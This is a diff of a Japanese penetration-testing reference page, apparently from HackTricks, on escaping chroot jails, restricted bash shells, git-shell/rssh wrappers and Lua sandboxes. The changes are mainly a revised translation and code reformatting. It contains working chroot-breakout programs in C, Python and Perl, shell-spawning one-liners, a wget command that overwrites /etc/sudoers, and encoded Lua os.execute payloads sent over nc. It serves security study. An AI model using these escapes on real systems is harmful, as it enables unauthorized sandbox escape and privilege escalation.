@@ -1,31 +1,32 @@
-# Jail からの脱出
+# <span class="translation-source-anchor" id="escaping-from-jails"></span>Jailからの脱出
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## **GTFOBins**
 
-**[**https://gtfobins.github.io/**](https://gtfobins.github.io) で、"Shell" property を持つ binary を実行できるか検索してください**
+**「Shell」プロパティを持つバイナリを実行できるか** [**https://gtfobins.github.io/**](https://gtfobins.github.io) **検索する**
 
-## Chroot からの脱出
+## <span class="translation-source-anchor" id="chroot-escapes"></span>chrootからの脱出
 
-[Wikipedia](https://en.wikipedia.org/wiki/Chroot#Limitations) より：chroot mechanism は、**特権を持つ**（**root**）**ユーザー**による意図的な改ざんを**防御することを目的としていません**。ほとんどの system では、chroot context は適切に stack されず、**十分な権限を持つ chroot 済みの program は、2 回目の chroot を実行して脱出できる場合があります**。\
-通常、これは脱出するために chroot 内で root になる必要があることを意味します。<sup>[[4]](#references)</sup>
+[Wikipedia](https://en.wikipedia.org/wiki/Chroot#Limitations)より：chrootの仕組みは、**特権を持つ**（**root**）**ユーザー**による意図的な改ざんを**防ぐことを目的としていません**。ほとんどのシステムでは、chroot環境は適切に入れ子にならず、十分な権限を持つchroot内のプログラムは、**2回目のchrootを実行して外部へ脱出できる場合があります**。\
+通常、脱出するにはchroot内でrootである必要があります。<sup>[[4]](#references)</sup>
 
 > [!TIP]
-> **tool** [**chw00t**](https://github.com/earthquake/chw00t) は、以下の scenario を悪用して `chroot` から脱出するために作成されました。<sup>[[1]](#references)[[5]](#references)</sup>
+> 次のような状況を悪用し、`chroot`から脱出するために、[**chw00t**](https://github.com/earthquake/chw00t)という**ツール**が作成されました。<sup>[[1]](#references)[[5]](#references)</sup>
 
-### Root + CWD
+### <span class="translation-source-anchor" id="root--cwd"></span>root権限 + カレント作業ディレクトリ
 
 > [!WARNING]
-> chroot 内で **root** であれば、**別の chroot** を作成して**脱出できます**。これは、2 つの chroot は（Linux では）共存できないためです。そのため、folder を作成し、その新しい folder に対して、**自分がその外側にいる状態で新しい chroot を作成**すると、今度は**新しい chroot の外側**にいることになり、したがって FS 内にいることになります。
+> chroot内で**root**であれば、**別のchrootを作成**することで**脱出できます**。これは（Linuxでは）2つのchrootを共存させられないためです。フォルダーを作成し、その新しいフォルダーに**新たなchrootを作成**して、そのときに**その外側にいる**と、今度は**新しいchrootの外側**にいることになり、したがってファイルシステム内にいることになります。
 >
-> これは通常、chroot が working directory を指定された場所に移動させないために発生します。そのため、chroot を作成しても、その外側にいることができます。<sup>[[4]](#references)[[5]](#references)</sup>
+> 通常、chrootは作業ディレクトリを指定した場所に移動しないため、chrootを作成してもその外側にいることができます。<sup>[[4]](#references)[[5]](#references)</sup>
 
-通常、chroot jail 内に `chroot` binary はありませんが、binary を**compile、upload、実行**することはできます：
+通常、chroot jail内に`chroot`バイナリは見つかりませんが、バイナリを**コンパイルしてアップロードし、実行する**ことはできます。:
 
 <details>
 
 <summary>C: break_chroot.c</summary>
+
 ```c
 #include <sys/stat.h>
 #include <stdlib.h>
@@ -35,55 +36,61 @@
 
 int main(void)
 {
-mkdir("chroot-dir", 0755);
-chroot("chroot-dir");
-for(int i = 0; i < 1000; i++) {
-chdir("..");
-}
-chroot(".");
-system("/bin/bash");
+    mkdir("chroot-dir", 0755);
+    chroot("chroot-dir");
+    for(int i = 0; i < 1000; i++) {
+        chdir("..");
+    }
+    chroot(".");
+    system("/bin/bash");
 }
 ```
+
 </details>
 
 <details>
 
 <summary>Python</summary>
+
 ```python
 #!/usr/bin/python
 import os
 os.mkdir("chroot-dir")
 os.chroot("chroot-dir")
 for i in range(1000):
-os.chdir("..")
+    os.chdir("..")
 os.chroot(".")
 os.system("/bin/bash")
 ```
+
 </details>
 
 <details>
 
 <summary>Perl</summary>
+
 ```perl
 #!/usr/bin/perl
 mkdir "chroot-dir";
 chroot "chroot-dir";
 foreach my $i (0..1000) {
-chdir ".."
+    chdir ".."
 }
 chroot ".";
 system("/bin/bash");
 ```
+
 </details>
 
-### Root + 保存した fd
+### <span class="translation-source-anchor" id="root--saved-fd"></span>Root + 保存済みFD
 
 > [!WARNING]
-> これは前のケースと似ていますが、このケースでは **attacker が現在のディレクトリへの file descriptor を保存**し、その後 **新しいフォルダーに chroot を作成**します。最後に、chroot の **外部**にあるその **FD** に **アクセス**できるため、それにアクセスして **escape**します。<sup>[[4]](#references)[[5]](#references)</sup>
+> これは前のケースと似ていますが、この場合は**攻撃者が現在のディレクトリへのファイル記述子を保存し**、その後**新しいフォルダーにchrootを作成します**。最後に、chrootの**外側**からその**FD**に**アクセス**できるため、それを使って**脱出します**。<sup>[[4]](#references)[[5]](#references)</sup>
 
 <details>
 
 <summary>C: break_chroot.c</summary>
+
 ```c
 #include <sys/stat.h>
 #include <stdlib.h>
@@ -93,68 +100,70 @@ system("/bin/bash");
 
 int main(void)
 {
-mkdir("tmpdir", 0755);
-dir_fd = open(".", O_RDONLY);
-if(chroot("tmpdir")){
-perror("chroot");
-}
-fchdir(dir_fd);
-close(dir_fd);
-for(x = 0; x < 1000; x++) chdir("..");
-chroot(".");
+    mkdir("tmpdir", 0755);
+    dir_fd = open(".", O_RDONLY);
+    if(chroot("tmpdir")){
+        perror("chroot");
+    }
+    fchdir(dir_fd);
+    close(dir_fd);
+    for(x = 0; x < 1000; x++) chdir("..");
+    chroot(".");
 }
 ```
+
 </details>
 
-### Root + Fork + UDS (Unix Domain Sockets)
+### <span class="translation-source-anchor" id="root--fork--uds-unix-domain-sockets"></span>Root + Fork + UDS（Unixドメインソケット）
 
 > [!WARNING]
-> FD は Unix Domain Sockets 経由で渡せるため、次の手順を実行します。
+> FDはUnixドメインソケット経由で渡せるため、次のようにします。:
 >
 > - 子プロセスを作成する（fork）
-> - 親プロセスと子プロセスが通信できるように UDS を作成する
-> - 子プロセスで別のフォルダーに対して chroot を実行する
-> - 親プロセスで、新しい子プロセスの chroot の外側にあるフォルダーの FD を作成する
-> - UDS を使用して、その FD を子プロセスに渡す
-> - 子プロセスでその FD に対して chdir する。これは chroot の外側にあるため、jail から脱出できる。<sup>[[5]](#references)[[6]](#references)</sup>
+> - 親プロセスと子プロセスが通信できるようにUDSを作成する
+> - 別のディレクトリで子プロセス内のchrootを実行する
+> - 親プロセスで、新しい子プロセスのchroot外にあるディレクトリのFDを作成する
+> - UDSを使って、そのFDを子プロセスに渡す
+> - 子プロセスでそのFDにchdirする。chrootの外にあるため、chroot jailから脱出できる。<sup>[[5]](#references)[[6]](#references)</sup>
 
-### Root + Mount
-
-> [!WARNING]
->
-> - root device (/) を chroot 内のディレクトリに Mount する
-> - そのディレクトリに chroot する
->
-> これは Linux で可能です。<sup>[[5]](#references)</sup>
-
-### Root + /proc
+### root + mount
 
 > [!WARNING]
 >
-> - procfs を chroot 内のディレクトリに Mount する（まだ存在しない場合）
-> - `/proc/1/root` のように、異なる root/cwd エントリを持つ pid を探す
-> - そのエントリに chroot する。<sup>[[4]](#references)[[5]](#references)[[7]](#references)</sup>
+> - ルートデバイス（/）をchroot内のディレクトリにマウントする
+> - そのディレクトリにchrootする
+>
+> これはLinuxで可能です。<sup>[[5]](#references)</sup>
 
-### Root(?) + Fork
+### root + /proc
 
 > [!WARNING]
 >
-> - Fork（子プロセス）を作成し、FS 内のより深い別のフォルダーに chroot して、そのフォルダーに CD する
-> - 親プロセスから、子プロセスが存在するフォルダーを、子プロセスの chroot より前のフォルダーに移動する
-> - この子プロセスは chroot の外側にいることになる。<sup>[[5]](#references)</sup>
+> - まだマウントされていない場合は、procfsをchroot内のディレクトリにマウントする
+> - /proc/1/rootのように、rootまたはcwdのエントリが異なるPIDを探す
+> - そのエントリにchrootする。<sup>[[4]](#references)[[5]](#references)[[7]](#references)</sup>
+
+### <span class="translation-source-anchor" id="root--fork"></span>root（?）+ fork
+
+> [!WARNING]
+>
+> - 子プロセスを作成し、ファイルシステム内のより深い別のディレクトリにchrootして、そこへ移動する
+> - 親プロセスから、子プロセスがいるディレクトリを、子プロセスのchrootより前の階層にあるディレクトリへ移動する
+> - この子プロセスはchrootの外にいることになる。<sup>[[5]](#references)</sup>
 
 ### ptrace
 
 > [!WARNING]
 >
-> - プロセスが `ptrace` で attach できるかどうかは、credentials、capabilities、および Yama などの有効な security modules に依存します。そのため、same-user debugging も system policy によって制限される場合があります。<sup>[[8]](#references)</sup>
-> - attach が許可されている場合、プロセスに ptrace して、その内部で shellcode を実行できます（[この例を参照](../interesting-files-permissions/linux-capabilities.md#cap_sys_ptrace)）。<sup>[[5]](#references)[[8]](#references)</sup>
+> - プロセスが`ptrace`でアタッチできるかどうかは、認証情報、ケイパビリティ、およびYamaなどの有効なセキュリティモジュールによって決まります。そのため、同じユーザーによるデバッグもシステムポリシーで制限される場合があります。<sup>[[8]](#references)</sup>
+> - アタッチが許可されていれば、プロセスにptraceでアタッチし、その内部でシェルコードを実行できます（[この例を参照](../interesting-files-permissions/linux-capabilities.md#cap_sys_ptrace)）。<sup>[[5]](#references)[[8]](#references)</sup>
 
-## Bash Jails
+## <span class="translation-source-anchor" id="bash-jails"></span>Bash jail
 
-### Enumeration
+### <span class="translation-source-anchor" id="enumeration"></span>列挙
 
-jail に関する情報を取得します。
+jailに関する情報を取得する:
+
 ```bash
 echo $0
 echo $SHELL
@@ -167,24 +176,30 @@ compgen -c | sort -u
 enable -a
 type -a bash sh rbash ssh vi vim less more man awk find tar zip git scp script 2>/dev/null
 ```
-### PATHの変更
 
-PATH env variableを変更できるか確認します。<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="modify-path"></span>PATHを変更する
+
+PATH環境変数を変更できるか確認する。<sup>[[2]](#references)</sup>
+
 ```bash
 echo $PATH #See the path of the executables that you can use
 PATH=/usr/local/sbin:/usr/sbin:/sbin:/usr/local/bin:/usr/bin:/bin #Try to change the path
 echo /home/* #List directory
 ```
-### vim の使用
 
-Vim が利用可能な場合は、`shell` オプションを実行可能な shell に設定し、`:shell` を呼び出します。<sup>[[10]](#references)</sup>
+### <span class="translation-source-anchor" id="using-vim"></span>vimを使う
+
+Vimが使える場合は、`shell`オプションを実行可能なシェルに設定し、`:shell`を実行します。<sup>[[10]](#references)</sup>
+
 ```bash
 :set shell=/bin/sh
 :shell
 ```
-### ページャーとヘルプビューアー
 
-多くの制限された環境では、**ページャー**や**ヘルプビューアー**が依然として利用できます。通常、`PATH` を再構築しようとするよりも、これらを悪用する方が迅速です。
+### <span class="translation-source-anchor" id="pagers-and-help-viewers"></span>ページャーとヘルプビューアー
+
+制限された環境でも、**ページャー**や**ヘルプビューアー**が使えることはよくあります。通常、`PATH`を再構築しようとするより、これらを悪用するほうが手早く済みます。
+
 ```bash
 less /etc/hosts
 !/bin/sh
@@ -194,15 +209,19 @@ man man
 
 man '-H/bin/sh #' man
 ```
-`git` が利用可能な場合、その `--paginate` オプションは出力を `less` または `$PAGER` に送信します。これは pager escape が利用可能な場合に便利です。<sup>[[9]](#references)</sup>
+
+`git`が使える場合、その`--paginate`オプションは出力を`less`または`$PAGER`に渡します。ページャーから脱出できる場合に便利です。<sup>[[9]](#references)</sup>
+
 ```bash
 PAGER='/bin/sh -c "exec sh 0<&1"' git -p help
 # Or: git help config
 # Then inside the pager: !/bin/sh
 ```
-### Common GTFOBins one-liners
 
-アクセス可能なバイナリが分かったら、まずは明らかな shell spawner をテストします。
+### <span class="translation-source-anchor" id="common-gtfobins-one-liners"></span>よく使われるGTFOBinsのワンライナー
+
+アクセス可能なバイナリがわかったら、まずは定番のシェル起動方法を試します。
+
 ```bash
 awk 'BEGIN {system("/bin/sh")}'
 find . -exec /bin/sh \; -quit
@@ -211,94 +230,112 @@ zip /tmp/zip.zip /etc/hosts -T --unzip-command='sh -c /bin/sh'
 script /dev/null -c bash
 ssh localhost /bin/sh
 ```
-許可された command を自由に実行するのではなく、**arguments を inject** することしかできない場合は、**GTFOArgs** も確認してください。<sup>[[17]](#references)</sup>
 
-### スクリプトの作成
+許可されたコマンドを自由に実行するのではなく、コマンドに**引数を注入**することしかできない場合は、**GTFOArgs**も確認してください。<sup>[[17]](#references)</sup>
 
-内容として _/bin/bash_ を持つ実行可能ファイルを作成できるか確認します。
+### <span class="translation-source-anchor" id="create-script"></span>スクリプトを作成
+
+内容が _/bin/bash_ の実行可能ファイルを作成できるか確認します
+
 ```bash
 red /bin/bash
 > w wx/path #Write /bin/bash in a writable and executable path
 ```
-### SSH から bash を取得する
 
-ssh 経由でアクセスしている場合、restricted login shell の代わりにサーバーへ**別のプログラム**を実行させられることがよくあります。<sup>[[14]](#references)</sup>
+### <span class="translation-source-anchor" id="get-bash-from-ssh"></span>SSH経由でBashを取得
+
+SSHで接続している場合、制限されたログインシェルの代わりに**別のプログラム**を実行するようサーバーに要求できることがよくあります。<sup>[[14]](#references)</sup>
+
 ```bash
 ssh -t user@<IP> bash # Get directly an interactive shell
 ssh user@<IP> -t "/bin/sh"
 ssh user@<IP> -t "bash --noprofile -i"
 ssh user@<IP> -t "() { :; }; sh -i "
 ```
-`ssh` がローカルで許可されている数少ないバイナリの1つである場合、**GTFOBin** として悪用できることも覚えておいてください。`LocalCommand` および `ProxyCommand` オプションは、ローカルで設定された補助コマンドを実行します。<sup>[[14]](#references)[[15]](#references)</sup>
+
+`ssh`がローカルで許可されている数少ないバイナリの1つであれば、**GTFOBin**としても悪用できることを覚えておきましょう。`LocalCommand`および`ProxyCommand`オプションは、ローカルで設定された補助コマンドを実行します。<sup>[[14]](#references)[[15]](#references)</sup>
+
 ```bash
 ssh localhost /bin/sh
 ssh -o PermitLocalCommand=yes -o LocalCommand=/bin/sh localhost
 ssh -o ProxyCommand=';/bin/sh 0<&2 1>&2' x
 ```
-### Declare
 
-Bashでは、namerefによって代入先が別の変数にリダイレクトされ、`BASH_CMDS`に要素を追加すると、そのコマンドがBash内部のcommand hash tableに追加されます。<sup>[[11]](#references)[[12]](#references)</sup>
+### <span class="translation-source-anchor" id="declare"></span>宣言
+
+Bashでは、namerefを使うと代入先が別の変数に切り替わります。また、`BASH_CMDS`に要素を追加すると、そのコマンドがBash内部のコマンドハッシュテーブルに登録されます。<sup>[[11]](#references)[[12]](#references)</sup>
+
 ```bash
 declare -n PATH; export PATH=/bin;bash -i
 
 BASH_CMDS[shell]=/bin/bash;shell -i
 ```
+
 ### Wget
 
-Wgetの`-O`オプションは、ダウンロードしたコンテンツを指定した出力ファイルに書き込みます。そのパスが書き込み可能な場合、`/etc/sudoers`などのファイルを上書きできます。<sup>[[13]](#references)</sup>
+Wgetの`-O`オプションは、ダウンロードした内容を指定した出力ファイルに書き込みます。そのパスへの書き込みが可能なら、`/etc/sudoers`などのファイルを上書きできます。<sup>[[13]](#references)</sup>
+
 ```bash
 wget http://127.0.0.1:8080/sudoers -O /etc/sudoers
 ```
-### Restricted shell wrappers (`git-shell`, `rssh`, `lshell`)
 
-一部の環境では、通常の `rbash` ではなく、`git-shell`、`rssh`、`lshell` などの **wrappers** に接続されます。
+### <span class="translation-source-anchor" id="restricted-shell-wrappers-git-shell-rssh-lshell"></span>制限付きシェルのラッパー（`git-shell`、`rssh`、`lshell`）
 
-- `git-shell` は、server-side Git commands と `~/git-shell-commands/` 内に存在するものだけを受け付けます。そのディレクトリが存在する場合は、`help` を実行して許可されているカスタムアクションを列挙します。そこに **write** できる場合、そのディレクトリに配置した実行ファイルはすべて到達可能になります。<sup>[[3]](#references)</sup>
-- `rssh` / `lshell` では、通常 `scp`、`sftp`、`rsync`、または Git-style operations のみが許可されます。その場合はまず **file write primitives** に注目します。`authorized_keys`、shell startup file、または helper script を書き込み可能な場所に upload し、その後 `ssh -t ...` で再接続します。
-- wrapper が command line のみを filter している場合は、到達可能な binaries を列挙し、そこから **GTFOBins / GTFOArgs** に戻って pivot します。
+環境によっては、通常の`rbash`ではなく、`git-shell`、`rssh`、`lshell`などの**ラッパー**が起動します。
 
-### その他の tricks
+- `git-shell`で受け付けられるのは、サーバー側のGitコマンドと`~/git-shell-commands/`内にあるものだけです。このディレクトリが存在する場合は、`help`を実行して、許可されているカスタムアクションを一覧表示します。そこへの**書き込み**が可能なら、そのディレクトリに配置した実行可能ファイルはすべて実行できるようになります。<sup>[[3]](#references)</sup>
+- `rssh` / `lshell`では通常、`scp`、`sftp`、`rsync`、またはGit形式の操作のみが許可されています。その場合は、まず**ファイル書き込みの手段**に注目します。書き込み可能な場所に`authorized_keys`、シェルの起動ファイル、または補助スクリプトをアップロードし、その後`ssh -t ...`で再接続します。
+- ラッパーがコマンドラインをフィルタリングするだけの場合は、アクセス可能なバイナリを列挙してから、**GTFOBins / GTFOArgs**に立ち返ります。
 
-以下も確認してください。
+### <span class="translation-source-anchor" id="other-tricks"></span>その他のテクニック
 
-- [**Fireshell Security - Restricted Linux Shell Escaping Techniques**](https://fireshellsecurity.team/restricted-linux-shell-escaping-techniques/)
-- [**SANS - Restricted Linux Shells からの Escaping**](https://www.sans.org/blog/escaping-restricted-linux-shells)
+こちらも参照してください：
+
+- [**Fireshell Security - 制限付きLinuxシェルのエスケープ手法**](https://fireshellsecurity.team/restricted-linux-shell-escaping-techniques/)
+- [**SANS - 制限付きLinuxシェルからのエスケープ**](https://www.sans.org/blog/escaping-restricted-linux-shells)
 - [**GTFOBins**](https://gtfobins.org/)
 - [**GTFOArgs**](https://gtfoargs.github.io/)
 
-**次のページも興味深いかもしれません。**
+**次のページも参考になるかもしれません：**
 
 {{#ref}}
 ../linux-basics/bypass-linux-restrictions/
 {{#endref}}
 
-## Python Jails
+## <span class="translation-source-anchor" id="python-jails"></span>Python Jail
 
-Python jails から escaping する tricks については、次のページを参照してください。
+Python Jailからの脱出方法については、次のページをご覧ください：
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/python/bypass-python-sandboxes/
 {{#endref}}
 
-## Lua Jails
+## <span class="translation-source-anchor" id="lua-jails"></span>Lua Jail
 
-このページでは、lua 内で access できる global functions を確認できます: [https://www.gammon.com.au/scripts/doc.php?general=lua_base](https://www.gammon.com.au/scripts/doc.php?general=lua_base)。<sup>[[16]](#references)</sup>
+このページでは、Lua内で使用できるグローバル関数を確認できます：[https://www.gammon.com.au/scripts/doc.php?general=lua_base](https://www.gammon.com.au/scripts/doc.php?general=lua_base)。<sup>[[16]](#references)</sup>
 
-標準の `load`、`string.char`、`os.execute` functions が利用可能な場合、これらを使ってこの chunk を build and run できます。<sup>[[16]](#references)</sup>
+標準の`load`、`string.char`、`os.execute`関数が利用できる場合、これらを使ってこのチャンクを構築して実行できます。<sup>[[16]](#references)</sup>
+
 ```bash
 load(string.char(0x6f,0x73,0x2e,0x65,0x78,0x65,0x63,0x75,0x74,0x65,0x28,0x27,0x6c,0x73,0x27,0x29))()
 ```
-テーブル関数は、ドット構文の代わりに `rawget` を使用して取得することもできます。<sup>[[16]](#references)</sup>
+
+ドット構文の代わりに`rawget`を使って、テーブル内の関数を取得することもできます。<sup>[[16]](#references)</sup>
+
 ```bash
 print(string.char(0x41, 0x42))
 print(rawget(string, "char")(0x41, 0x42))
 ```
-`pairs`を使用してライブラリテーブルを列挙します。<sup>[[16]](#references)</sup>
+
+`pairs`を使うと、ライブラリテーブルを列挙できます。<sup>[[16]](#references)</sup>
+
 ```bash
 for k,v in pairs(string) do print(k,v) end
 ```
-`pairs` がテーブルのインデックスを列挙する順序は未指定であるため、特定の関数が最初に現れることを前提にしてはいけません。特定の関数を1つ実行する必要がある場合は、異なる lua environments を読み込み、library の最初の関数を呼び出すことで brute force attack を実行できます。<sup>[[16]](#references)</sup>
+
+`pairs`がテーブルのインデックスを列挙する順序は未定義なので、特定の関数が最初に現れることを前提にしないでください。特定の関数を実行する必要がある場合は、異なるLua環境を読み込み、ライブラリの最初の関数を呼び出す総当たり攻撃を実行できます。<sup>[[16]](#references)</sup>
+
 ```bash
 #In this scenario you could BF the victim that is generating a new lua environment
 #for every interaction with the following line and when you are lucky
@@ -309,28 +346,31 @@ for k,chr in pairs(string) do print(chr(0x6f,0x73,0x2e,0x65,0x78)) end
 #and "char" from string library, and the use both to execute a command
 for i in seq 1000; do echo "for k1,chr in pairs(string) do for k2,exec in pairs(os) do print(k1,k2) print(exec(chr(0x6f,0x73,0x2e,0x65,0x78,0x65,0x63,0x75,0x74,0x65,0x28,0x27,0x6c,0x73,0x27,0x29))) break end break end" | nc 10.10.10.10 10006 | grep -A5 "Code: char"; done
 ```
-**interactive lua shell を取得**: 制限された lua shell 内にいる場合、`debug.debug()` を呼び出すことで新しい lua shell（おそらく制限なし）を取得できます。これにより interactive mode に入ります。<sup>[[16]](#references)</sup>
+
+**対話型Luaシェルを取得する**：制限付きのLuaシェル内にいる場合、`debug.debug()`を呼び出すと対話モードに入り、新しい（そしてできれば制限のない）Luaシェルを取得できます。<sup>[[16]](#references)</sup>
+
 ```bash
 debug.debug()
 ```
+
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [Chw00t: Various chroot Solutions からの脱出方法 (Bucsay Balazs、DeepSec talk and slides)](https://www.youtube.com/watch?v=UO618TeyCWo)
-- [2] [GNU Bash Reference Manual – Restricted Shell](https://www.gnu.org/software/bash/manual/html_node/The-Restricted-Shell.html)
+- [1] [Chw00t：さまざまなchroot環境から脱出する方法（Bucsay Balazs、DeepSecでの講演とスライド）](https://www.youtube.com/watch?v=UO618TeyCWo)
+- [2] [GNU Bashリファレンスマニュアル – 制限付きシェル](https://www.gnu.org/software/bash/manual/html_node/The-Restricted-Shell.html)
 - [3] [git-shell – Git Documentation](https://git-scm.com/docs/git-shell)
-- [4] [chroot(2) – Linux manual page](https://man7.org/linux/man-pages/man2/chroot.2.html)
-- [5] [chw00t – chroot escape tool](https://github.com/earthquake/chw00t)
-- [6] [unix(7) – Linux manual page](https://man7.org/linux/man-pages/man7/unix.7.html)
-- [7] [proc_pid_root(5) – Linux manual page](https://man7.org/linux/man-pages/man5/proc_pid_root.5.html)
-- [8] [ptrace(2) – Linux manual page](https://man7.org/linux/man-pages/man2/ptrace.2.html)
+- [4] [chroot(2) – Linuxマニュアルページ](https://man7.org/linux/man-pages/man2/chroot.2.html)
+- [5] [chw00t – chroot脱出ツール](https://github.com/earthquake/chw00t)
+- [6] [unix(7) – Linuxマニュアルページ](https://man7.org/linux/man-pages/man7/unix.7.html)
+- [7] [proc_pid_root(5) – Linuxマニュアルページ](https://man7.org/linux/man-pages/man5/proc_pid_root.5.html)
+- [8] [ptrace(2) – Linuxマニュアルページ](https://man7.org/linux/man-pages/man2/ptrace.2.html)
 - [9] [git – Git Documentation](https://git-scm.com/docs/git)
-- [10] [:shell – Vim documentation](https://vimhelp.org/various.txt.html#%3Ashell)
-- [11] [Bash Builtins – GNU Bash Reference Manual](https://www.gnu.org/software/bash/manual/html_node/Bash-Builtins.html)
-- [12] [Bash Variables – GNU Bash Reference Manual](https://www.gnu.org/software/bash/manual/html_node/Bash-Variables.html)
-- [13] [GNU Wget Manual](https://www.gnu.org/software/wget/manual/wget.html)
-- [14] [ssh(1) – OpenBSD manual page](https://man.openbsd.org/ssh)
-- [15] [ssh_config(5) – OpenBSD manual page](https://man.openbsd.org/ssh_config)
-- [16] [Lua 5.4 Reference Manual](https://www.lua.org/manual/5.4/manual.html)
-- [17] [GTFOArgs: Argument Injection Exploitation Vector List](https://gtfoargs.github.io/)
+- [10] [:shell – Vimドキュメント](https://vimhelp.org/various.txt.html#%3Ashell)
+- [11] [Bash 組み込みコマンド – GNU Bash リファレンスマニュアル](https://www.gnu.org/software/bash/manual/html_node/Bash-Builtins.html)
+- [12] [Bash 変数 – GNU Bash リファレンスマニュアル](https://www.gnu.org/software/bash/manual/html_node/Bash-Variables.html)
+- [13] [GNU Wget マニュアル](https://www.gnu.org/software/wget/manual/wget.html)
+- [14] [ssh(1) – OpenBSD マニュアルページ](https://man.openbsd.org/ssh)
+- [15] [ssh_config(5) – OpenBSD マニュアルページ](https://man.openbsd.org/ssh_config)
+- [16] [Lua 5.4 リファレンスマニュアル](https://www.lua.org/manual/5.4/manual.html)
+- [17] [GTFOArgs：引数インジェクション攻撃ベクトル一覧](https://gtfoargs.github.io/)
 
 {{#include ../../banners/hacktricks-training.md}}
